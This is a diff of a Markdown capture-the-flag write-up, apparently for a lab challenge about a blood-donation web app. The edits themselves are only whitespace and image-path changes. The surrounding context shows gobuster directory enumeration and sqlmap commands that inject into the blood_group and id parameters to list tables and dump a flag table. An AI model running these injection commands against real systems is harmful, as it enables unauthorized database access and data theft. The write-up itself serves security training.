@@ -12,7 +12,7 @@ I used `gobuster` with a common word list from [Daniel Miessler's list](https://
 $ gobuster dir -u http://<target>.com/ -w DanielMiesslerSecLists/Discovery/Web-Content/common.txt
 ```
 
-But did not receive any positive results. From the description of the challenge, it appears that this application relates  to "_Blood Donations_". Thus, I tried the directory `/blood`, and it worked.
+But did not receive any positive results. From the description of the challenge, it appears that this application relates to "_Blood Donations_". Thus, I tried the directory `/blood`, and it worked.
 
 ### SQL Injection with `sqlmap`
 
@@ -49,21 +49,17 @@ $ sqlmap -r req.txt -p blood_group --current-user
 $ sqlmap -r req.txt -p blood_group -D blood --tables
 ```
 
-<figure><img src="../../.gitbook/assets/image (7) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (7) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 ```bash
 $ sqlmap -r req.txt -p blood_group -D blood -T flag --dump
 ```
 
+<figure><img src="../../.gitbook/assets/image (5) (1) (1) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
+2. `GET blood/view.php?id=1`
 
-<figure><img src="../../.gitbook/assets/image (5) (1) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
-
-
-
-2. `GET blood/view.php?id=1`&#x20;
-
-The outputs are the same for each options as the ones above respectively.&#x20;
+The outputs are the same for each options as the ones above respectively.
 
 ```bash
 $ sqlmap http://10.10.181.14/blood/view.php?id=1 --current-user
